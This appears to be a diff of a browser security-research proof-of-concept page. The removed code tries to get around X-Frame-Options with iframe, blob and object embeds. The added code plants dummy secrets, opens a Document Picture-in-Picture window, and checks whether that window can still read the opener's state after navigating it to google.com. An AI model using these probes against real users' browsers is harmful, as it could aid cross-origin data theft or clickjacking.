@@ -1,18 +1,36 @@
 <!DOCTYPE html><html><head><meta charset="utf-8"></head><body>
-<button onclick="run()">XFO bypass</button><pre id="o"></pre>
+<button onclick="run()">open DocPiP → navigate opener</button>
+<pre id="o"></pre>
 <script>
-function run(){
+async function run(){
   const o=document.getElementById('o');
-  window.addEventListener('message',e=>{if(e.data==='xfo-loaded')o.textContent+='!! blob intermediary loaded target\n'});
-  // direct
-  const f1=document.createElement('iframe');f1.src='https://google.com';f1.style.cssText='width:600px;height:200px';
-  f1.onload=()=>o.textContent+='direct iframe loaded (cek content)\n';document.body.appendChild(f1);
-  // blob intermediary
-  const h='<iframe src="https://google.com" style="width:100%;height:100%;border:none"></iframe><script>document.querySelector("iframe").onload=()=>parent.postMessage("xfo-loaded","*")<\/script>';
-  const f2=document.createElement('iframe');f2.src=URL.createObjectURL(new Blob([h],{type:'text/html'}));f2.style.cssText='width:600px;height:200px';document.body.appendChild(f2);
-  // object embed
-  const ob=document.createElement('object');ob.data='https://google.com';ob.type='text/html';ob.style.cssText='width:600px;height:200px';
-  ob.onload=()=>o.textContent+='!! object embed loaded\n';document.body.appendChild(ob);
-  o.textContent+='testing XFO bypass...\n';
+  if(!('documentPictureInPicture'in window)){o.textContent+='DocumentPictureInPicture not supported\n';return}
+  document.title='SECRET-PAGE-'+crypto.randomUUID();
+  document.cookie='session=sensitive-value-123';
+  window.__secret='private-data-'+Date.now();
+  o.textContent+='planted: title='+document.title+'\n';
+  const pip=await documentPictureInPicture.requestWindow({width:400,height:200});
+  pip.document.body.innerHTML='<pre id="p"></pre>';
+  const p=pip.document.getElementById('p');
+  // pip reads opener state
+  const probe=()=>{
+    try{p.textContent='opener.title: '+window.opener?.document?.title+'\n'}catch(e){}
+    try{p.textContent+='opener.__secret: '+window.__secret+'\n'}catch(e){}
+    try{p.textContent+='opener.location: '+location.href+'\n'}catch(e){}
+    try{p.textContent+='opener.cookie: '+document.cookie+'\n'}catch(e){}
+    try{
+      // try to read opener's NEW document after navigation
+      const body=window.document.body.textContent.slice(0,200);
+      p.textContent+='opener body: '+body+'\n';
+    }catch(e){p.textContent+='opener body: '+e.message+'\n'}
+  };
+  probe();
+  setInterval(probe,2000);
+  // navigate opener after 4s
+  setTimeout(()=>{
+    o.textContent+='navigating opener to google.com in 1s...\n';
+    o.textContent+='PiP window stays open. watch if it can still read opener state.\n';
+    setTimeout(()=>location.replace('https://google.com'),1000);
+  },3000);
 }
 </script></body></html>
